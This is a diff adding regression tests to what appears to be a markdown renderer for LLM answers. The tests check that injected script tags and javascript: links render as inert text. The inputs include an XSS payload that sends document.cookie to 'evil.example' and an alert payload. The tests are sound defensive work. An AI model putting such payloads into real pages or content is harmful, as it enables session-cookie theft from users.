@@ -336,3 +336,36 @@ describe('formatCitationLabel', () => {
     assert.equal(formatCitationLabel({}), 'Source');
   });
 });
+
+// ── LLM-answer injection regression ───────────────────────────────────────────
+
+describe('LLM answer injection safety', () => {
+  it('a model answer containing a script tag renders the tag as literal text, not a node', () => {
+    // If a model echoes injected content, the renderer must not create
+    // executable markup. The script tag becomes text content, not an element.
+    const attack = inspect(parseMarkdown('<script>document.cookie="x=1"</script>'));
+    assert.ok(!attack.types.includes('script' as never));
+    assert.match(attack.text, /<script>/);
+    assert.deepEqual(attack.hrefs, []);
+  });
+
+  it('a model answer containing a javascript: link does not produce a rendered href', () => {
+    const attack = inspect(
+      parseMarkdown('[click here](javascript:fetch("https://evil.example/steal?q="+document.cookie))'),
+    );
+    assert.ok(!attack.hrefs.some((h) => /javascript:/i.test(h)));
+    // The raw markdown is kept as text since the href is unsafe
+    assert.match(attack.text, /click here/);
+  });
+
+  it('mixed hostile and legitimate content in one answer keeps only the safe link', () => {
+    const mixed = inspect(
+      parseMarkdown(
+        '[bad](javascript:alert(1)) and [paper](https://doi.org/10.1016/j.array.2026.101419).',
+      ),
+    );
+    assert.deepEqual(mixed.hrefs, ['https://doi.org/10.1016/j.array.2026.101419']);
+    // The unsafe link text is still visible, just not as a hyperlink
+    assert.match(mixed.text, /\[bad\]/);
+  });
+});
